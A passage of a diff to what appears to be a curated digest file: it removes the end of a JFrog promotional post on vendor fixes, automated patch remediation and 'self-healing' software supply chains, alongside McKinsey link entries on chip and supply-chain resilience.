-Fix providers often specialize in particular software ecosystems, so drawing on an ecosystem of providers can help broaden coverage. In our view, reducing this risk requires two critical capabilities: high-quality patches across software ecosystems and a control plane designed to automate remediation at the binary level.
-
-Close the loop with zero-touch remediation
-
-A patch sitting in a vendor’s repository does nothing for an artifact already running in production. Artifactory can act as the control plane that ingests each fix from supported partners. JFrog Security can then apply a selected fix according to the customer’s policy and context, and produce a signed evidence chain that can support audit reviews. The goal is a self-healing software supply chain and zero-touch remediation that aims to help customers patch in hours rather than days. For branches past their end of life, migration remains the durable fix.
-
-Ready for the Next Black October?
-
-When the next disclosure lands, what is affected, and can we fix it in hours rather than days? Organizations that can provide a quality answer will weather the next crowded month. Those that cannot will spend it searching.
-
-Move From Disclosure to Fix in Hours
-
-Patching at scale takes a single source of truth, trusted fixes from an ecosystem of partners, and a universal control plane that applies them automatically. See how zero-touch remediation and the self-healing software supply chain work in your own environment: schedule a demo, take an online tour, or start a free trial of the JFrog Platform.
-
 ### [Supply chain resilience in a semiconductor-powered world](https://www.mckinsey.com/industries/semiconductors/our-insights/supply-chain-resilience-in-a-semiconductor-powered-world)
 n/d · McKinsey Insights · McKinsey
 Evidence: first-party · single source · excerpt only
@@ -43656,8 +44216,4 @@ Evidence: first-party · single source · excerpt only
 > Amid rising risks of obsolescence and geopolitical disruptions, manufacturers that treat chip choices as strategic decisions and establish long-term supply stability will gain a...
 
 Amid rising risks of obsolescence and geopolitical disruptions, manufacturers that treat chip choices as strategic decisions and establish long-term supply stability will gain a competitive advantage.
-
-### [Agentic supply chain: A new operating model for a volatile world](https://www.mckinsey.com/capabilities/operations/our-insights/agentic-supply-chain-a-new-operating-model-for-a-volatile-world)
-n/d · McKinsey Insights · McKinsey
-Evidence: first-party · single source · no text
 
